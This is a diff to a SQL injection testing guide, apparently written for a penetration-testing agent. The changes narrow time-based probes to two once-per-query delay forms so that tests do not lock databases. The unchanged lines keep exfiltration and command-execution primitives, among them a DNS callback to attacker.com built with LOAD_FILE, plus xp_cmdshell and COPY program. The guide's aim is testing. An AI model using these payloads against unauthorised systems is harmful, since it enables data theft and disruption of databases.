@@ -36,8 +36,14 @@ SQLi remains one of the most durable and impactful vulnerability classes. Modern
 - Diff status/body/length/ETag
 
 **Time-Based**
-- `SLEEP`/`pg_sleep`/`WAITFOR`
-- Use subselect gating to avoid global latency noise
+- Last choice, only when neither error-based nor boolean checks can answer
+- A delay call in a condition runs once for every row the query reads. On a real table it can block the database for hours, and closing the connection does not stop it
+- Send only the two forms below, which run once per query, with a plain number of 5 seconds or less, one request at a time:
+  - MySQL/MariaDB: `IF(<condition>,(SELECT 0 FROM (SELECT SLEEP(1)) AS x),0)`
+  - PostgreSQL: `CASE WHEN <condition> THEN (SELECT 0 FROM pg_sleep(1)) ELSE 0 END`
+- `(SELECT SLEEP(1))` without the derived table still runs once per row
+- No other database has a form shown to be safe: prove the injection another way or record it as not tested
+- Never send a query built to be slow: `BENCHMARK`, large `generate_series` or `REPEAT`, joined system tables
 
 **Out-of-Band (OAST)**
 - DNS/HTTP callbacks via DB-specific primitives
@@ -50,7 +56,7 @@ SQLi remains one of the most durable and impactful vulnerability classes. Modern
 - Error-based: `extractvalue()`/`updatexml()` (older), JSON functions for error shaping
 - File IO: `LOAD_FILE()`, `SELECT ... INTO DUMPFILE/OUTFILE` (requires FILE privilege, secure_file_priv)
 - OOB/DNS: `LOAD_FILE(CONCAT('\\\\',database(),'.attacker.com\\a'))`
-- Time: `SLEEP(n)`, `BENCHMARK`
+- Time: only the MySQL form under Time-Based
 - JSON: `JSON_EXTRACT`/`JSON_SEARCH` with crafted paths; GIS funcs sometimes leak
 
 ### PostgreSQL
@@ -58,7 +64,7 @@ SQLi remains one of the most durable and impactful vulnerability classes. Modern
 - Version/user/db: `version()`, `current_user`, `current_database()`
 - Error-based: raise exception via unsupported casts or division by zero; `xpath()` errors in xml2
 - OOB: `COPY (program ...)` or dblink/foreign data wrappers (when enabled); http extensions
-- Time: `pg_sleep(n)`
+- Time: only the PostgreSQL form under Time-Based
 - Files: `COPY table TO/FROM '/path'` (requires superuser), `lo_import`/`lo_export`
 - JSON/JSONB: operators `->`, `->>`, `@>`, `?|` with lateral/CTE for blind extraction
 
@@ -67,14 +73,14 @@ SQLi remains one of the most durable and impactful vulnerability classes. Modern
 - Version/db/user: `@@version`, `db_name()`, `system_user`, `user_name()`
 - OOB/DNS: `xp_dirtree`, `xp_fileexist`; HTTP via OLE automation (`sp_OACreate`) if enabled
 - Exec: `xp_cmdshell` (often disabled), `OPENROWSET`/`OPENDATASOURCE`
-- Time: `WAITFOR DELAY '0:0:5'`; heavy functions cause measurable delays
+- Time: no safe form, so do not use a delay
 - Error-based: convert/parse, divide by zero, `FOR XML PATH` leaks
 
 ### Oracle
 
 - Version/db/user: banner from `v$version`, `ora_database_name`, `user`
 - OOB: `UTL_HTTP`/`DBMS_LDAP`/`UTL_INADDR`/`HTTPURITYPE` (permissions dependent)
-- Time: `dbms_lock.sleep(n)`
+- Time: no safe form, so do not use a delay
 - Error-based: `to_number`/`to_date` conversions, `XMLType`
 - File: `UTL_FILE` with directory objects (privileged)
 
@@ -91,7 +97,7 @@ SQLi remains one of the most durable and impactful vulnerability classes. Modern
 - Branch on single-bit predicates using `SUBSTRING`/`ASCII`, `LEFT`/`RIGHT`, or JSON/array operators
 - Binary search on character space for fewer requests
 - Encode outputs (hex/base64) to normalize
-- Gate delays inside subqueries to reduce noise: `AND (SELECT CASE WHEN (predicate) THEN pg_sleep(0.5) ELSE 0 END)`
+- If only a delay can answer, put the predicate in `<condition>` of a form under Time-Based, never inside the delay call
 
 ### Out-of-Band
 
@@ -118,7 +124,7 @@ SQLi remains one of the most durable and impactful vulnerability classes. Modern
 ### Uncommon Contexts
 
 - ORDER BY/GROUP BY/HAVING with `CASE WHEN` for boolean channels
-- LIMIT/OFFSET: inject into OFFSET to produce measurable timing or page shape
+- LIMIT/OFFSET: inject into OFFSET to change the page shape
 - Full-text/search helpers: `MATCH AGAINST`, `to_tsvector`/`to_tsquery` with payload mixing
 - XML/JSON functions: error generation via malformed documents/paths
 
@@ -145,9 +151,9 @@ SQLi remains one of the most durable and impactful vulnerability classes. Modern
 
 1. **Identify query shape** - SELECT/INSERT/UPDATE/DELETE, presence of WHERE/ORDER/GROUP/LIMIT/OFFSET
 2. **Determine input influence** - User input in identifiers vs values
-3. **Confirm injection class** - Reflective errors, boolean diffs, timing, or out-of-band callbacks
-4. **Choose quietest oracle** - Prefer error-based or boolean over noisy time-based
-5. **Establish extraction channel** - UNION (if visible), error-based, boolean bit extraction, time-based, or OAST/DNS
+3. **Confirm injection class** - Reflective errors, boolean diffs, or out-of-band callbacks; a delay only as under Time-Based
+4. **Choose quietest oracle** - Prefer error-based or boolean; a delay is the last choice
+5. **Establish extraction channel** - UNION (if visible), error-based, boolean bit extraction, or OAST/DNS
 6. **Pivot to metadata** - version, current user, database name
 7. **Target high-value tables** - auth bypass, role changes, filesystem access if feasible
 
@@ -175,7 +181,7 @@ SQLi remains one of the most durable and impactful vulnerability classes. Modern
 
 ## Pro Tips
 
-1. Pick the quietest reliable oracle first; avoid noisy long sleeps
+1. Pick the quietest reliable oracle first; never a delay outside the two forms under Time-Based
 2. Normalize responses (length/ETag/digest) to reduce variance when diffing
 3. Aim for metadata then jump directly to business-critical tables; minimize lateral noise
 4. When UNION fails, switch to error- or blind-based bit extraction; prefer OAST when available
